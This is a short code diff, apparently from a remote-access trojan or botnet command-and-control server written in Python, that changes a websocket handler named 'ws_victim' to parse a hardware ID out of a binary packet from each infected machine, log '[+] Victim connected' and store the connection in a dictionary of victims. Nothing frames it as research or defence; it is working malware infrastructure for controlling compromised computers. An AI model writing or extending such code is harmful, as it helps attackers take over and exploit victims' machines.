@@ -113,11 +113,18 @@ def ws_victim(ws):
     victim_id = "Unknown"
     try:
         init_data = ws.receive()
-        if init_data:
-            victim_id = init_data.decode('utf-8', errors='ignore')
+        if init_data and len(init_data) > 5:
+            p_type = struct.unpack('B', init_data[4:5])[0]
+            if p_type == 0x01:
+                hwid_bytes = init_data[5:]
+                victim_id = hwid_bytes.decode('utf-8', errors='ignore').strip()
+            
+        if not victim_id:
+            victim_id = "Unknown_PC"
             
         print(f"[+] Victim connected: {victim_id}")
         victims[victim_id] = ws
+        
         while True:
             data = ws.receive()
             if data:
